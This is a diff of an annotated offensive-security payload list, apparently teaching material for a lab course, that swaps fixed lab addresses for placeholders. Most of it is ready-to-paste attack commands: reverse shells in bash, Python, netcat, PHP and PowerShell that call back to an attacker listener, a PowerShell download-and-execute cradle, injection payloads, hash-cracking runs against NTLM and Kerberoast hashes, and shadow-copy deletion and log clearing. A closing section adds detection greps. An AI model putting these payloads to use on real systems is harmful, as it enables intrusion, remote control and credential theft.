@@ -1,26 +1,35 @@
 ETHICAL EDGE — PAYLOAD LIST (annotated)
-Lab use only: 127.0.0.1 / your own lab VM / scanme.nmap.org. Nothing else.
+Lab use only: your own lab VM / 127.0.0.1 / scanme.nmap.org. Nothing else.
 Each line: the command, then what it does / how to use it.
+
+PLACEHOLDERS — swap the CAPS word for your own value:
+  TARGET     = the host/IP you're testing. Your lab VM, 127.0.0.1, or scanme.nmap.org.
+               NEVER a site you don't own or aren't authorized to test.
+  YOUR-IP    = your own machine (the attacker/listener). Use 127.0.0.1 when it's all one box.
+  PORT       = a port you choose for the listener, e.g. 4444. Must match on both sides.
+  SCRIPT.ps1 = the name of your script file.
+  WORDLIST   = path to a wordlist, e.g. ~/wordlists/rockyou.txt
+  HASHFILE   = the file holding the hash(es) you're cracking, e.g. hashes.txt
 
 
 # ── REVERSE SHELLS (P.1) ──────────────────────────────────────────
 # A reverse shell makes a target connect back to you so you can type commands on it.
 # Step 1: start a listener on YOUR box. Step 2: run a payload on the target.
 
-nc -lvnp 4444
-# LISTENER. Waits on port 4444 for the target to call back. Run this first, leave it open.
+nc -lvnp PORT
+# LISTENER. Waits on PORT for the target to call back. Run this first, leave it open. (e.g. nc -lvnp 4444)
 
-bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
-# PAYLOAD (Linux/Mac). The classic bash reverse shell. Run on the target; your listener gets a prompt.
+bash -i >& /dev/tcp/YOUR-IP/PORT 0>&1
+# PAYLOAD (Linux/Mac). Classic bash reverse shell. YOUR-IP/PORT = your listener. In the lab: /dev/tcp/127.0.0.1/4444
 
-python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("127.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
-# PAYLOAD. Same thing in Python — use when the target has no bash /dev/tcp.
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("YOUR-IP",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+# PAYLOAD. Same thing in Python — use when the target has no bash /dev/tcp. Swap YOUR-IP and PORT.
 
-rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 127.0.0.1 4444 >/tmp/f
-# PAYLOAD. Netcat + named pipe — use when nc has no -e option.
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc YOUR-IP PORT >/tmp/f
+# PAYLOAD. Netcat + named pipe — use when nc has no -e option. Swap YOUR-IP and PORT.
 
-php -r '$s=fsockopen("127.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
-# PAYLOAD. PHP reverse shell — use on a web server you've already popped.
+php -r '$s=fsockopen("YOUR-IP",PORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+# PAYLOAD. PHP reverse shell — use on a web server you've already popped. Swap YOUR-IP and PORT.
 
 python3 -c 'import pty;pty.spawn("/bin/bash")'
 # Upgrade a dumb shell to a real terminal (tab, arrows). Run on the target after you get a shell.
@@ -31,12 +40,13 @@ stty raw -echo; fg
 export TERM=xterm
 # Run back on the target so clear/less/vim display correctly.
 
-msfvenom -p linux/x64/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f elf -o shell.elf
-# Builds a reverse-shell as a standalone file. Referenced for understanding only — not run in this course.
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=YOUR-IP LPORT=PORT -f elf -o SCRIPT.elf
+# Builds a reverse-shell as a file (SCRIPT.elf = output name). Referenced for understanding only — not run here.
 
 
 # ── INJECTION (P.2 / 2.2) ─────────────────────────────────────────
-# Injection = feeding input that the app mistakes for code. Paste these into the vulnerable field/URL.
+# Injection = feeding input the app mistakes for code. Paste the payload into the vulnerable field/URL.
+# In the curl examples, swap TARGET for your lab host (127.0.0.1 in this course).
 
 ' OR '1'='1
 # SQL injection. Makes a login's WHERE clause always true → log in with no valid password.
@@ -86,82 +96,84 @@ $(id)
 http://127.0.0.1/admin
 # SSRF. Fed to a URL-fetch feature, makes the SERVER request its own internal admin page.
 
-curl "http://127.0.0.1:5000/login?user=admin&pw=' OR '1'='1"
-# Full example: fires the SQLi bypass above at the lab login endpoint.
+curl "http://TARGET:5000/login?user=admin&pw=' OR '1'='1"
+# Full example: fires the SQLi bypass at the login endpoint. TARGET = your lab host (127.0.0.1).
 
-curl "http://127.0.0.1:5000/hello?name=<script>alert(1)</script>"
-# Full example: fires the XSS payload at the lab's echo endpoint.
+curl "http://TARGET:5000/hello?name=<script>alert(1)</script>"
+# Full example: fires the XSS payload at the echo endpoint. Swap TARGET.
 
-curl "http://127.0.0.1:5000/ping?host=127.0.0.1;id"
-# Full example: fires command injection at the lab's "ping" endpoint.
+curl "http://TARGET:5000/ping?host=127.0.0.1;id"
+# Full example: fires command injection at the "ping" endpoint. Swap TARGET.
 
 
 # ── RECON (P.3) ───────────────────────────────────────────────────
 # Recon maps the target before you attack: what's running and what paths exist.
+# TARGET = your lab VM or scanme.nmap.org (the only internet host licensed for scan practice).
 
-nmap -sV -sC scanme.nmap.org
+nmap -sV -sC TARGET
 # Scan: finds open ports, service versions (-sV), runs default info scripts (-sC).
 
-nmap --script vuln scanme.nmap.org
-# Runs Nmap's vulnerability-check scripts against the target.
+nmap --script vuln TARGET
+# Runs Nmap's vulnerability-check scripts against TARGET.
 
-nmap --script http-enum -p80 scanme.nmap.org
+nmap --script http-enum -p80 TARGET
 # Finds interesting web paths (admin panels, backups) on port 80.
 
-nmap --script "smb-*" -p445 192.168.1.10
+nmap --script "smb-*" -p445 TARGET
 # Enumerates Windows file sharing (SMB). Your OWN lab host only.
 
 nmap --script ssl-enum-ciphers -p443 TARGET
 # Grades the HTTPS/TLS config (weak ciphers, old protocols).
 
-ffuf -u http://127.0.0.1:8000/FUZZ -w ~/wordlists/common.txt
-# Directory brute-force: swaps each wordlist line into FUZZ to find hidden pages.
+ffuf -u http://TARGET:8000/FUZZ -w WORDLIST
+# Directory brute-force: swaps each WORDLIST line into FUZZ to find hidden pages.
 
-gobuster dir -u http://127.0.0.1:8000 -w ~/wordlists/common.txt -x php,txt,zip
+gobuster dir -u http://TARGET:8000 -w WORDLIST -x php,txt,zip
 # Same as ffuf; -x also tries each word as .php/.txt/.zip (e.g. backup.zip).
 
 python3 -m http.server 8000
-# Spins up a throwaway web server on port 8000 to practice the scanners against.
+# Spins up a throwaway web server on port 8000 (your TARGET) to practice the scanners against.
 
 
 # ── PASSWORD CRACKING (P.4 / 1.3) ─────────────────────────────────
-# Cracking = guessing the password that produced a stolen hash. Make your OWN hashes to practice.
+# Cracking = guessing the password behind a stolen hash. Make your OWN hashes to practice.
+# HASHFILE = file of hashes, WORDLIST = your wordlist.
 
-printf 'autumn2024' | md5 -q > hashes.txt
-# Make a test MD5 hash (macOS) and save it to hashes.txt.
+printf 'autumn2024' | md5 -q > HASHFILE
+# Make a test MD5 hash (macOS) and save it to HASHFILE (e.g. hashes.txt).
 
-printf 'autumn2024' | md5sum | cut -d' ' -f1 > hashes.txt
+printf 'autumn2024' | md5sum | cut -d' ' -f1 > HASHFILE
 # Same, on Linux/Kali (md5sum isn't on macOS by default).
 
-hashcat -m 0 -a 0 hashes.txt ~/wordlists/rockyou.txt
-# Crack: -m 0 = MD5, -a 0 = try every word in the rockyou wordlist.
+hashcat -m 0 -a 0 HASHFILE WORDLIST
+# Crack: -m 0 = MD5, -a 0 = try every word in WORDLIST.
 
-hashcat -m 0 -a 0 hashes.txt ~/wordlists/rockyou.txt -r $(brew --prefix)/share/hashcat/rules/best64.rule
+hashcat -m 0 -a 0 HASHFILE WORDLIST -r $(brew --prefix)/share/hashcat/rules/best64.rule
 # Same, plus rules (-r) that mutate words (Password -> P@ssw0rd!). The real workhorse.
 
-hashcat -m 0 -a 3 hashes.txt '?l?l?l?l?l?l?d?d?d?d'
+hashcat -m 0 -a 3 HASHFILE '?l?l?l?l?l?l?d?d?d?d'
 # Mask attack (-a 3): brute-force a known shape. Here: 6 lowercase + 4 digits.
 
-hashcat -m 1000 ntlm_hashes.txt ~/wordlists/rockyou.txt -r best64.rule
+hashcat -m 1000 HASHFILE WORDLIST -r best64.rule
 # Crack Windows NTLM hashes (-m 1000) looted from a lab machine.
 
-hashcat -m 13100 kerberoast.txt ~/wordlists/rockyou.txt
+hashcat -m 13100 HASHFILE WORDLIST
 # Crack Kerberoast tickets (-m 13100) from Active Directory.
 
-hashcat -m 3200 -a 0 bc.txt ~/wordlists/rockyou.txt
+hashcat -m 3200 -a 0 HASHFILE WORDLIST
 # Try to crack a bcrypt hash (-m 3200) — watch how slow it is vs MD5. That slowness is the defense.
 
-john --format=raw-md5 hashes.txt
+john --format=raw-md5 HASHFILE
 # John the Ripper: auto wordlist+rules against MD5 hashes. (hashcat alternative.)
 
-john --format=raw-md5 --wordlist=~/wordlists/rockyou.txt --rules hashes.txt
-# John with an explicit wordlist and rules enabled.
+john --format=raw-md5 --wordlist=WORDLIST --rules HASHFILE
+# John with an explicit WORDLIST and rules enabled.
 
-john --show --format=raw-md5 hashes.txt
+john --show --format=raw-md5 HASHFILE
 # Print the passwords John has already cracked.
 
 python3 -c 'import bcrypt;print(bcrypt.hashpw(b"autumn2024",bcrypt.gensalt()).decode())'
-# Make a bcrypt hash to practice against (needs: pip install bcrypt). Save it to bc.txt.
+# Make a bcrypt hash to practice against (needs: pip install bcrypt). Save it to HASHFILE.
 
 
 # ── WINDOWS / POWERSHELL (own lab VM only) ────────────────────────
@@ -179,20 +191,20 @@ Get-LocalUser; Get-LocalGroupMember Administrators
 ipconfig /all; Get-NetTCPConnection -State Listen
 # Network config and which ports the box is listening on.
 
-nltest /dclist:lab.local
-# Finds the domain controllers in an Active Directory domain.
+nltest /dclist:DOMAIN
+# Finds the domain controllers. Swap DOMAIN for your AD domain (e.g. lab.local).
 
 Get-ADUser -Filter * -Properties * | select SamAccountName,MemberOf
 # Lists AD users and their group memberships (needs RSAT installed).
 
-$c=New-Object Net.Sockets.TCPClient('127.0.0.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';$sr=([Text.Encoding]::ASCII).GetBytes($sb2);$s.Write($sr,0,$sr.Length);$s.Flush()}
-# PowerShell reverse shell (one line). The Windows version of the bash /dev/tcp payload.
+$c=New-Object Net.Sockets.TCPClient('YOUR-IP',PORT);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';$sr=([Text.Encoding]::ASCII).GetBytes($sb2);$s.Write($sr,0,$sr.Length);$s.Flush()}
+# PowerShell reverse shell (one line). Windows version of the bash /dev/tcp payload. Swap YOUR-IP and PORT.
 
-IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1:8000/lab.ps1')
-# "Download cradle": pull a script from your lab server and run it in memory (never touches disk).
+IEX (New-Object Net.WebClient).DownloadString('http://YOUR-IP:8000/SCRIPT.ps1')
+# "Download cradle": pull SCRIPT.ps1 from your lab server (YOUR-IP) and run it in memory.
 
-powershell -nop -w hidden -enc <base64>
-# Runs a base64-encoded command hidden — how attackers obfuscate PowerShell.
+powershell -nop -w hidden -enc BASE64
+# Runs a base64-encoded command hidden. BASE64 = your encoded command — how attackers obfuscate PowerShell.
 
 vssadmin delete shadows /all
 # Deletes Windows shadow-copy backups. A classic ransomware precursor — shown so you can detect it.
@@ -202,9 +214,10 @@ wevtutil cl Security
 
 
 # ── DETECTION (blue team — spot the attacks above) ────────────────
+# LOGFILE = the log you're searching, e.g. access.log
 
-grep -E "('|union|select|<script|onerror|;|\$\(|\|)" access.log
-# Scans web logs for injection/XSS signatures.
+grep -E "('|union|select|<script|onerror|;|\$\(|\|)" LOGFILE
+# Scans a web log for injection/XSS signatures.
 
 lsof -i -nP | grep -E 'bash|python|nc|sh '
 # Lists shells holding a network connection = possible live reverse shell.
